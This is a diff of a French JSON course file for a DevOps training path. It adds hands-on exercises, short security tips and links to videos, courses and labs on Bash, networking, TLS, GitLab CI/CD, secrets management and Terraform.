+            {
+              "type": "doc",
+              "titre": "Documentation Trivy",
+              "source": "trivy.dev",
+              "url": "https://trivy.dev/docs/latest/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Docker",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/docker"
+            }
+          ]
         }
       ]
     },
@@ -957,8 +1546,49 @@
               "legende": "Un script de vérification robuste",
               "code": "#!/usr/bin/env bash\nset -euo pipefail\n\nurl=\"${1:?usage: check.sh URL}\"\nif curl -fsS \"$url/health\" > /dev/null; then\n  echo \"OK : $url répond\"\nelse\n  echo \"ÉCHEC : $url ne répond pas\" >&2\n  exit 1\nfi"
             },
-            "a_retenir": "0 veut dire succès. set -euo pipefail et des guillemets autour des variables évitent la plupart des scripts qui « réussissent » en silence."
-          }
+            "a_retenir": "0 veut dire succès. set -euo pipefail et des guillemets autour des variables évitent la plupart des scripts qui « réussissent » en silence.",
+            "a_reproduire": [
+              "Écris un script qui prend un dossier en argument et refuse de tourner sans argument.",
+              "Ajoute set -euo pipefail et observe ce qui se passe quand une commande échoue.",
+              "Passe ton script dans shellcheck et corrige ce qu'il signale."
+            ],
+            "securite": {
+              "texte": "Mets toujours les variables entre guillemets, ne fais jamais eval d'une donnée saisie, et ne mets pas de mot de passe en dur : lis-le dans une variable d'environnement fournie par la CI.",
+              "codex": "shebang"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Scripting Bash, un exemple pour apprendre",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWpGvmy-ddJeDxxw2-QZ-AGp"
+            },
+            {
+              "type": "video",
+              "titre": "Bash Scripting Tutorial for Beginners (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=PNhq_4d-5ek"
+            },
+            {
+              "type": "cours",
+              "titre": "Variables en Bash",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/exploiter/scripts/variables-bash/"
+            },
+            {
+              "type": "cours",
+              "titre": "Écrire des scripts robustes",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/exploiter/scripts/scripts-robustes/"
+            },
+            {
+              "type": "lab",
+              "titre": "Terminal Ubuntu dans le navigateur",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/playgrounds/scenario/ubuntu"
+            }
+          ]
         },
         {
           "id": "scr-python",
@@ -1005,8 +1635,43 @@
               "legende": "Vérifier une API en Python",
               "code": "import os, sys\nimport requests\n\nurl = os.environ.get(\"API_URL\", \"http://localhost:8080\")\ntry:\n    r = requests.get(f\"{url}/health\", timeout=5)\n    r.raise_for_status()\n    print(\"OK\", r.json())\nexcept requests.RequestException as e:\n    print(f\"ÉCHEC : {e}\", file=sys.stderr)\n    sys.exit(1)"
             },
-            "a_retenir": "Un venv par projet, des dépendances figées dans requirements.txt, et un code de sortie non nul en cas d'échec."
-          }
+            "a_retenir": "Un venv par projet, des dépendances figées dans requirements.txt, et un code de sortie non nul en cas d'échec.",
+            "a_reproduire": [
+              "Crée un environnement virtuel, installe requests et fige la version dans requirements.txt.",
+              "Écris un script qui appelle une API avec un timeout et sort en code 1 si elle ne répond pas.",
+              "Lis l'URL de l'API dans une variable d'environnement au lieu de l'écrire en dur."
+            ],
+            "securite": {
+              "texte": "Fige les versions des dépendances et scanne-les (pip-audit, Trivy) : une bibliothèque compromise s'exécute avec les droits de ton script. N'utilise pas shell=True avec une donnée externe.",
+              "codex": "venv"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Python : tutos et formation",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWr7m35ZLEul4lFJQfO4PfGQ"
+            },
+            {
+              "type": "cours",
+              "titre": "Premiers pas en Python",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/developper/programmation/python/premiers-pas/"
+            },
+            {
+              "type": "cours",
+              "titre": "Les exceptions",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/developper/programmation/python/exceptions/"
+            },
+            {
+              "type": "lab",
+              "titre": "Terminal Ubuntu dans le navigateur",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/playgrounds/scenario/ubuntu"
+            }
+          ]
         }
       ]
     },
@@ -1077,8 +1742,49 @@
               "legende": "Voir ses adresses et les ports ouverts",
               "code": "ip -br addr              # adresses de la machine\nip route                 # passerelle par défaut\nss -tlnp                 # ports TCP en écoute et processus associés"
             },
-            "a_retenir": "Adresse = quelle machine, port = quel service. Un /24 contient 256 adresses, un /16 en contient 65 536."
-          }
+            "a_retenir": "Adresse = quelle machine, port = quel service. Un /24 contient 256 adresses, un /16 en contient 65 536.",
+            "a_reproduire": [
+              "Affiche tes adresses avec ip a et repère l'adresse privée et son masque CIDR.",
+              "Liste les ports en écoute avec ss -tlnp et identifie le service derrière chacun.",
+              "Ouvre un port avec nc -l 9000 dans un terminal et connecte-toi dessus depuis un autre."
+            ],
+            "securite": {
+              "texte": "Chaque port ouvert est une porte d'entrée. Un service qui écoute sur 0.0.0.0 est joignable de partout ; s'il ne sert qu'en local, fais-le écouter sur 127.0.0.1.",
+              "codex": "port-reseau"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Netcat : 0 to hero",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWr5BceQz8UuB8wDFxLDYoE2"
+            },
+            {
+              "type": "cours",
+              "titre": "IP et sous-réseaux",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/reseaux/fondamentaux/ip-sous-reseaux/"
+            },
+            {
+              "type": "cours",
+              "titre": "TCP et UDP",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/reseaux/fondamentaux/tcp-udp/"
+            },
+            {
+              "type": "lab",
+              "titre": "Terminal Ubuntu dans le navigateur",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/playgrounds/scenario/ubuntu"
+            },
+            {
+              "type": "lab",
+              "titre": "Labs réseau et conteneurs",
+              "source": "iximiuz Labs",
+              "url": "https://labs.iximiuz.com/"
+            }
+          ]
         },
         {
           "id": "res-dns-http",
@@ -1126,8 +1832,49 @@
               "legende": "Interroger le DNS et un service HTTP",
               "code": "dig +short api.exemple.fr          # adresse(s) renvoyée(s)\ncurl -I https://api.exemple.fr     # en-têtes et code de réponse\ncurl -v https://api.exemple.fr 2>&1 | grep -i 'expire'   # date d'expiration du certificat"
             },
-            "a_retenir": "4xx : la requête est en cause, 5xx : le serveur est en cause. Si le nom ne se résout pas, inutile de chercher plus loin."
-          }
+            "a_retenir": "4xx : la requête est en cause, 5xx : le serveur est en cause. Si le nom ne se résout pas, inutile de chercher plus loin.",
+            "a_reproduire": [
+              "Interroge le DNS avec dig exemple.fr +short, puis demande un enregistrement MX.",
+              "Regarde les en-têtes d'une réponse HTTP avec curl -I https://exemple.fr.",
+              "Suis une redirection HTTP vers HTTPS avec curl -IL."
+            ],
+            "securite": {
+              "texte": "HTTPS protège le contenu, pas l'accès : un pare-feu doit fermer tout ce qui n'est pas nécessaire. Côté DNS, une entrée oubliée qui pointe vers une ressource supprimée peut être reprise par un attaquant.",
+              "codex": "pare-feu"
+            }
+          },
+          "ressources": [
+            {
+              "type": "cours",
+              "titre": "DNS",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/reseaux/fondamentaux/dns/"
+            },
+            {
+              "type": "cours",
+              "titre": "HTTP et HTTPS",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/reseaux/fondamentaux/http-https/"
+            },
+            {
+              "type": "cours",
+              "titre": "Le pare-feu",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/reseaux/fondamentaux/pare-feu/"
+            },
+            {
+              "type": "video",
+              "titre": "iptables pour débuter",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWrI_ri_djf3R3RCyDOsyKoC"
+            },
+            {
+              "type": "lab",
+              "titre": "Terminal Ubuntu dans le navigateur",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/playgrounds/scenario/ubuntu"
+            }
+          ]
         },
         {
           "id": "res-diagnostic",
@@ -1174,8 +1921,49 @@
               "legende": "Diagnostiquer « le site ne répond pas »",
               "code": "dig +short app.exemple.fr        # 1. le nom se résout ?\nping -c 3 10.0.1.15              # 2. la machine répond ? (ICMP parfois bloqué)\nnc -zv 10.0.1.15 443             # 3. le port est joignable ?\ncurl -v https://app.exemple.fr   # 4. le service répond correctement ?\nss -tlnp | grep 443              # sur le serveur : qui écoute ?"
             },
-            "a_retenir": "Refused = rien n'écoute ; timeout = quelque chose bloque. Testez dans l'ordre DNS, machine, port, application."
-          }
+            "a_retenir": "Refused = rien n'écoute ; timeout = quelque chose bloque. Testez dans l'ordre DNS, machine, port, application.",
+            "a_reproduire": [
+              "Teste couche par couche un site : ping, dig, nc -zv sur le port, puis curl -v.",
+              "Fais échouer une connexion vers un port fermé, puis vers une IP qui ne répond pas : compare « refused » et « timeout ».",
+              "Capture quelques paquets avec sudo tcpdump -i any port 53 pendant un dig."
+            ],
+            "securite": {
+              "texte": "Un timeout peut venir d'un pare-feu qui fait son travail : vérifie la règle avant de l'ouvrir. Ne laisse pas un port ouvert « pour tester » après le dépannage.",
+              "codex": "curl"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "tcpdump pour débuter",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWoZKR8XLO-ijfbcN5PSJ-PM"
+            },
+            {
+              "type": "cours",
+              "titre": "Synthèse du diagnostic réseau",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/reseaux/fondamentaux/synthese-diagnostic/"
+            },
+            {
+              "type": "cours",
+              "titre": "Diagnostic réseau sous Linux",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/reseau/diagnostic/"
+            },
+            {
+              "type": "lab",
+              "titre": "Terminal Ubuntu dans le navigateur",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/playgrounds/scenario/ubuntu"
+            },
+            {
+              "type": "lab",
+              "titre": "Labs réseau et conteneurs",
+              "source": "iximiuz Labs",
+              "url": "https://labs.iximiuz.com/"
+            }
+          ]
         },
         {
           "id": "res-tls-proxy",
@@ -1224,9 +2012,48 @@
               "legende": "Vérifier un certificat et un upstream",
               "code": "openssl s_client -connect app.exemple.fr:443 </dev/null 2>/dev/null | openssl x509 -noout -subject -dates\ncurl -sv https://app.exemple.fr 2>&1 | grep -E 'subject|expire|HTTP/'\nsudo tail -f /var/log/nginx/error.log\nss -ltnp | grep 3000              # l'application écoute-t-elle ?"
             },
-            "a_retenir": "Erreur de certificat : lis la date, le nom et la chaîne. 502 : l'application derrière ne répond pas, le proxy n'y est pour rien."
+            "a_retenir": "Erreur de certificat : lis la date, le nom et la chaîne. 502 : l'application derrière ne répond pas, le proxy n'y est pour rien.",
+            "a_reproduire": [
+              "Affiche la date d'expiration d'un certificat avec openssl s_client puis openssl x509 -noout -dates.",
+              "Installe nginx et configure-le en reverse proxy vers une petite application sur le port 3000.",
+              "Arrête l'application et observe le 502 renvoyé par le proxy."
+            ],
+            "securite": {
+              "texte": "Ne désactive jamais la vérification des certificats (curl -k, verify=False) en production. La clé privée du certificat reste sur le serveur, lisible par le seul service qui en a besoin.",
+              "codex": "tls"
+            }
           },
           "ressources": [
+            {
+              "type": "video",
+              "titre": "OpenSSL pour débuter",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWoyjDsm9XEAod3WpEQWYqaK"
+            },
+            {
+              "type": "video",
+              "titre": "Traefik : tutos et formation",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWpdJrBM_tNWzanTBAO3ZmcN"
+            },
+            {
+              "type": "cours",
+              "titre": "Diagnostiquer TLS",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/reseaux/fondamentaux/tls-diagnostic/"
+            },
+            {
+              "type": "cours",
+              "titre": "Générer des certificats",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/reseaux/fondamentaux/generer-certificats/"
+            },
+            {
+              "type": "lab",
+              "titre": "Terminal Ubuntu dans le navigateur",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/playgrounds/scenario/ubuntu"
+            },
             {
               "type": "doc",
               "titre": "Comment fonctionne Let’s Encrypt",
@@ -1244,12 +2071,6 @@
               "titre": "502 Bad Gateway",
               "source": "MDN",
               "url": "https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Status/502"
-            },
-            {
-              "type": "lab",
-              "titre": "Bac à sable Ubuntu",
-              "source": "Killercoda",
-              "url": "https://killercoda.com/playgrounds/scenario/ubuntu"
             }
           ]
         }
@@ -1326,8 +2147,43 @@
               "legende": "Choisir le bon modèle",
               "code": "Machine virtuelle à administrer         → IaaS\nDéployer une API sans gérer le serveur  → PaaS (App Service, Cloud Run…)\nUtiliser une messagerie en ligne        → SaaS"
             },
-            "a_retenir": "Plus le service est géré, moins tu as à administrer, mais tes données et tes accès restent toujours sous ta responsabilité."
-          }
+            "a_retenir": "Plus le service est géré, moins tu as à administrer, mais tes données et tes accès restent toujours sous ta responsabilité.",
+            "a_reproduire": [
+              "Classe trois services que tu utilises (une messagerie, une VM, une base gérée) en IaaS, PaaS ou SaaS.",
+              "Avec le calculateur de prix de ton fournisseur, estime le coût mensuel d'une petite VM allumée 24 h sur 24, puis seulement en journée.",
+              "Dessine qui gère quoi (toi ou le fournisseur) pour une VM et pour une base gérée."
+            ],
+            "securite": {
+              "texte": "La majorité des incidents cloud viennent d'erreurs du client : stockage public par erreur, droits trop larges, clés d'accès qui traînent. Active la double authentification et préfère des identifiants courts.",
+              "codex": "responsabilite-partagee"
+            }
+          },
+          "ressources": [
+            {
+              "type": "cours",
+              "titre": "Le parcours cloud",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/cloud/parcours/"
+            },
+            {
+              "type": "cours",
+              "titre": "IAM",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/cloud/securite/iam/"
+            },
+            {
+              "type": "cours",
+              "titre": "FinOps et coûts",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/cloud/gouvernance/finops-et-couts/"
+            },
+            {
+              "type": "doc",
+              "titre": "Azure Fundamentals (AZ-900)",
+              "source": "Microsoft Learn",
+              "url": "https://learn.microsoft.com/fr-fr/training/courses/az-900t00"
+            }
+          ]
         },
         {
           "id": "cloud-azure",
@@ -1374,8 +2230,43 @@
               "legende": "Créer un groupe de ressources et un réseau avec Azure CLI",
               "code": "az login\naz group create --name rg-demo --location francecentral\naz network vnet create -g rg-demo -n vnet-demo \\\n  --address-prefix 10.0.0.0/16 --subnet-name snet-app --subnet-prefixes 10.0.1.0/24\naz group delete --name rg-demo   # tout supprimer d'un coup"
             },
-            "a_retenir": "Un groupe de ressources par application et par environnement : facile à comprendre, à facturer et à supprimer."
-          }
+            "a_retenir": "Un groupe de ressources par application et par environnement : facile à comprendre, à facturer et à supprimer.",
+            "a_reproduire": [
+              "Avec un compte gratuit, crée un groupe de ressources et un VNet avec az group create et az network vnet create.",
+              "Ajoute un NSG qui n'autorise SSH que depuis ton adresse IP.",
+              "Supprime le groupe de ressources à la fin pour ne rien payer."
+            ],
+            "securite": {
+              "texte": "Ne laisse jamais SSH ou RDP ouverts à tout Internet : passe par Azure Bastion ou limite l'adresse source. Donne aux pipelines une identité dédiée, limitée à un groupe de ressources.",
+              "codex": "iam"
+            }
+          },
+          "ressources": [
+            {
+              "type": "cours",
+              "titre": "Microsoft Azure",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/cloud/azure/"
+            },
+            {
+              "type": "cours",
+              "titre": "Comptes et hiérarchie",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/cloud/gouvernance/comptes-et-hierarchie/"
+            },
+            {
+              "type": "cours",
+              "titre": "Moindre privilège dans le cloud",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/cloud/securite/moindre-privilege/"
+            },
+            {
+              "type": "doc",
+              "titre": "Démarrer avec Azure CLI",
+              "source": "Microsoft Learn",
+              "url": "https://learn.microsoft.com/fr-fr/cli/azure/get-started-with-azure-cli"
+            }
+          ]
         }
       ]
     },
@@ -1447,8 +2338,49 @@
               "legende": "Les étapes d'un pipeline type",
               "code": "push → build → tests unitaires → analyse (lint, sécurité)\n     → image publiée dans le registre\n     → déploiement en recette → tests de fumée\n     → déploiement en production (manuel ou automatique)"
             },
-            "a_retenir": "CI = intégrer et tester souvent. CD = toujours être prêt à livrer (livraison) ou livrer automatiquement (déploiement)."
-          }
+            "a_retenir": "CI = intégrer et tester souvent. CD = toujours être prêt à livrer (livraison) ou livrer automatiquement (déploiement).",
+            "a_reproduire": [
+              "Dessine les étapes d'un pipeline pour une application que tu connais : build, tests, scan, déploiement.",
+              "Repère dans un projet open source son fichier de pipeline et identifie chaque étape.",
+              "Note ce qui est automatique et ce qui demande une validation humaine."
+            ],
+            "securite": {
+              "texte": "Le pipeline a accès au code, aux secrets et à la production : c'est une cible de choix. Il doit lui-même être protégé (branches protégées, runners maîtrisés, droits minimaux).",
+              "codex": "pipeline"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Devenir DevOps : CI/CD",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWrBPMKFniOiMyLMdxlgFhrG"
+            },
+            {
+              "type": "cours",
+              "titre": "Qu’est-ce qu’un pipeline CI/CD",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/definition/"
+            },
+            {
+              "type": "cours",
+              "titre": "CI ou CD",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/ci-vs-cd/"
+            },
+            {
+              "type": "cours",
+              "titre": "Bonnes pratiques",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/bonnes-pratiques/"
+            },
+            {
+              "type": "lab",
+              "titre": "Cours GitLab pas à pas",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/parker-smits/course/gitlab"
+            }
+          ]
         },
         {
           "id": "cicd-gitlab",
@@ -1495,8 +2427,49 @@
               "legende": "Un pipeline minimal pour une application Node.js",
               "code": "stages: [build, test]\n\nbuild:\n  stage: build\n  image: node:22-alpine\n  script:\n    - npm ci\n    - npm run build\n\ntest:\n  stage: test\n  image: node:22-alpine\n  script:\n    - npm ci\n    - npm test"
             },
-            "a_retenir": "Les stages s'exécutent dans l'ordre, les jobs d'un stage en parallèle. Chaque job démarre dans un environnement neuf : rien n'est partagé sans artefact ou cache."
-          }
+            "a_retenir": "Les stages s'exécutent dans l'ordre, les jobs d'un stage en parallèle. Chaque job démarre dans un environnement neuf : rien n'est partagé sans artefact ou cache.",
+            "a_reproduire": [
+              "Crée un .gitlab-ci.yml avec deux stages, build et test, et pousse-le.",
+              "Fais échouer volontairement un test et lis le journal du job jusqu'à la vraie erreur.",
+              "Valide ton fichier avec l'éditeur de pipeline de GitLab avant de pousser."
+            ],
+            "securite": {
+              "texte": "Une image de job non épinglée (node:latest) peut changer sans prévenir. Épingle les versions et ne lance pas de jobs sensibles sur des runners partagés que tu ne maîtrises pas.",
+              "codex": "gitlab-ci-yml"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "GitLab CI/CD : tutos et formation",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWrRoZZXv0xf71mvT4E0QDOF"
+            },
+            {
+              "type": "video",
+              "titre": "GitLab CI CD Tutorial for Beginners (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=qP8kir2GUgo"
+            },
+            {
+              "type": "cours",
+              "titre": "Ton premier pipeline GitLab",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/gitlab/fondamentaux/premier-pipeline/"
+            },
+            {
+              "type": "cours",
+              "titre": "Lire les logs d’un job",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/gitlab/fondamentaux/debug-logs/"
+            },
+            {
+              "type": "lab",
+              "titre": "Cours GitLab pas à pas",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/parker-smits/course/gitlab"
+            }
+          ]
         },
         {
           "id": "cicd-gitlab-avance",
@@ -1542,8 +2515,49 @@
               "legende": "Construire, publier puis déployer sur décision",
               "code": "build:\n  stage: build\n  script: npm ci && npm run build\n  cache: { key: npm, paths: [.npm/] }\n  artifacts: { paths: [dist/], expire_in: 1 week }\n\ndeploy_prod:\n  stage: deploy\n  script: ./deploy.sh \"$CI_COMMIT_SHORT_SHA\"\n  rules:\n    - if: $CI_COMMIT_BRANCH == \"main\"\n      when: manual"
             },
-            "a_retenir": "L'artefact transmet un résultat, le cache accélère. Les secrets vivent dans les paramètres du projet, protégés et masqués, jamais dans le fichier."
-          }
+            "a_retenir": "L'artefact transmet un résultat, le cache accélère. Les secrets vivent dans les paramètres du projet, protégés et masqués, jamais dans le fichier.",
+            "a_reproduire": [
+              "Ajoute un cache pour node_modules et compare la durée de deux exécutions.",
+              "Transmets le dossier dist d'un job de build à un job de déploiement avec artifacts.",
+              "Ajoute une règle pour que le déploiement ne tourne que sur main, et seulement à la main."
+            ],
+            "securite": {
+              "texte": "Les artefacts sont téléchargeables par les membres du projet : n'y mets jamais de secret. Un job de déploiement en production doit être manuel ou protégé, et limité aux branches protégées.",
+              "codex": "variable-ci"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "GitLab CI/CD : tutos et formation",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWrRoZZXv0xf71mvT4E0QDOF"
+            },
+            {
+              "type": "cours",
+              "titre": "Variables de CI",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/gitlab/fondamentaux/variables/"
+            },
+            {
+              "type": "cours",
+              "titre": "Artefacts et cache",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/gitlab/fondamentaux/artifacts-cache/"
+            },
+            {
+              "type": "cours",
+              "titre": "Les règles (rules)",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/gitlab/fondamentaux/rules/"
+            },
+            {
+              "type": "lab",
+              "titre": "Cours GitLab pas à pas",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/parker-smits/course/gitlab"
+            }
+          ]
         },
         {
           "id": "cicd-secrets",
@@ -1591,9 +2605,48 @@
               "legende": "Lire un secret pendant le job, via OIDC",
               "code": "deploy:\n  id_tokens:\n    VAULT_ID_TOKEN:\n      aud: https://vault.exemple.fr\n  secrets:\n    DB_PASSWORD:\n      vault: app/db/password@secret\n  script:\n    - ./deploy.sh      # jamais de echo $DB_PASSWORD"
             },
-            "a_retenir": "Un secret qui a fuité se révoque d'abord ; le nettoyage vient ensuite. Le base64 n'est pas du chiffrement."
+            "a_retenir": "Un secret qui a fuité se révoque d'abord ; le nettoyage vient ensuite. Le base64 n'est pas du chiffrement.",
+            "a_reproduire": [
+              "Crée une variable masquée et protégée dans GitLab, puis utilise-la dans un job sur main.",
+              "Vérifie qu'un job sur une autre branche n'y a pas accès.",
+              "Installe gitleaks et lance-le sur un dépôt de test qui contient un faux secret."
+            ],
+            "securite": {
+              "texte": "Si un secret fuit, on le révoque d'abord, on nettoie ensuite. L'objectif est d'avoir de moins en moins de secrets permanents : jetons courts par OIDC et gestionnaire de secrets.",
+              "codex": "gestionnaire-secrets"
+            }
           },
           "ressources": [
+            {
+              "type": "cours",
+              "titre": "Les secrets en CI/CD",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/secrets/secrets-ci-cd/"
+            },
+            {
+              "type": "cours",
+              "titre": "Secrets dans le code et Git",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/secrets/secrets-code-git/"
+            },
+            {
+              "type": "cours",
+              "titre": "Secrets GitLab",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/gitlab/securite/secrets/"
+            },
+            {
+              "type": "cours",
+              "titre": "Identité des machines (workload identity)",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/secrets/identite-machine-workload-identity/"
+            },
+            {
+              "type": "lab",
+              "titre": "Cours GitLab pas à pas",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/parker-smits/course/gitlab"
+            },
             {
               "type": "doc",
               "titre": "GitLab CI/CD variables",
@@ -1690,8 +2743,43 @@
               "legende": "Décrire plutôt qu'exécuter",
               "code": "# Impératif : une suite d'ordres\naz group create -n rg-app -l francecentral\n\n# Déclaratif : l'état voulu (Terraform)\nresource \"azurerm_resource_group\" \"app\" {\n  name     = \"rg-app\"\n  location = \"francecentral\"\n}"
             },
-            "a_retenir": "On décrit l'état voulu, l'outil fait le reste, et rien ne se modifie à la main : sinon le code ne dit plus la vérité."
-          }
+            "a_retenir": "On décrit l'état voulu, l'outil fait le reste, et rien ne se modifie à la main : sinon le code ne dit plus la vérité.",
+            "a_reproduire": [
+              "Écris en quelques lignes la différence entre un script qui crée un serveur et un fichier qui le décrit.",
+              "Lance deux fois de suite terraform apply sur une configuration simple : constate que le second ne change rien.",
+              "Modifie une ressource à la main puis lance terraform plan pour voir la dérive."
+            ],
+            "securite": {
+              "texte": "Le code d'infrastructure se relit et se scanne comme le reste : des outils comme Checkov ou Trivy repèrent un stockage public ou un port grand ouvert avant le déploiement.",
+              "codex": "iac"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Terraform : tutos et formation",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWrpWnv05paAdqbFbV6gApHx"
+            },
+            {
+              "type": "video",
+              "titre": "Terraform explained in 15 mins (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=l5k1ai_GBDE"
+            },
+            {
+              "type": "cours",
+              "titre": "Découvrir Terraform",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/infra-as-code/provisionnement/terraform/decouvrir/"
+            },
+            {
+              "type": "lab",
+              "titre": "Labs Terraform gratuits",
+              "source": "KodeKloud",
+              "url": "https://kodekloud.com/free-labs/terraform"
+            }
+          ]
         },
         {
           "id": "tf-bases",
@@ -1738,8 +2826,43 @@
               "legende": "Le cycle de base",
               "code": "terraform init                 # providers et backend\nterraform fmt -check && terraform validate\nterraform plan -out=tfplan     # ce qui va changer\nterraform apply tfplan         # appliquer exactement ce plan\nterraform destroy              # tout supprimer (environnement de test)"
             },
-            "a_retenir": "On ne lance jamais apply sans avoir lu le plan. Un -/+ signifie que la ressource sera détruite puis recréée."
-          }
+            "a_retenir": "On ne lance jamais apply sans avoir lu le plan. Un -/+ signifie que la ressource sera détruite puis recréée.",
+            "a_reproduire": [
+              "Écris une configuration qui crée un fichier local avec le provider local, puis lance init, plan et apply.",
+              "Change le contenu du fichier et lis le plan avant d'appliquer.",
+              "Détruis tout avec terraform destroy."
+            ],
+            "securite": {
+              "texte": "Lis toujours le plan avant d'appliquer, surtout les lignes « destroy ». Épingle la version des providers dans le fichier de verrouillage, versionné avec le code.",
+              "codex": "plan-terraform"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Terraform : tutos et formation",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWrpWnv05paAdqbFbV6gApHx"
+            },
+            {
+              "type": "cours",
+              "titre": "Premières infrastructures",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/infra-as-code/provisionnement/terraform/premieres-infras/"
+            },
+            {
+              "type": "doc",
+              "titre": "Tutoriels Terraform",
+              "source": "HashiCorp",
+              "url": "https://developer.hashicorp.com/terraform/tutorials"
+            },
+            {
+              "type": "lab",
+              "titre": "Labs Terraform gratuits",
+              "source": "KodeKloud",
+              "url": "https://kodekloud.com/free-labs/terraform"
+            }
+          ]
         },
         {
           "id": "tf-hcl",
@@ -1785,8 +2908,43 @@
               "legende": "Une configuration paramétrée",
               "code": "variable \"env\" { type = string }\n\nlocals {\n  prefixe = \"app-${var.env}\"\n}\n\nresource \"azurerm_resource_group\" \"app\" {\n  name     = \"rg-${local.prefixe}\"\n  location = \"francecentral\"\n  tags     = { env = var.env }\n}\n\noutput \"groupe\" { value = azurerm_resource_group.app.name }"
             },
-            "a_retenir": "resource crée, data lit. Les références entre ressources donnent l'ordre automatiquement ; les variables séparent le code des valeurs."
-          }
+            "a_retenir": "resource crée, data lit. Les références entre ressources donnent l'ordre automatiquement ; les variables séparent le code des valeurs.",
+            "a_reproduire": [
+              "Remplace une valeur en dur par une variable avec une valeur par défaut, puis surcharge-la avec un fichier .tfvars.",
+              "Ajoute un output et lis-le avec terraform output.",
+              "Crée deux ressources dont l'une référence l'autre et observe l'ordre de création."
+            ],
+            "securite": {
+              "texte": "Marque les variables sensibles avec sensitive = true pour qu'elles n'apparaissent pas dans les sorties. Ne versionne pas un .tfvars qui contient des mots de passe.",
+              "codex": "variable-terraform"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Terraform : tutos et formation",
+              "source": "Xavki",
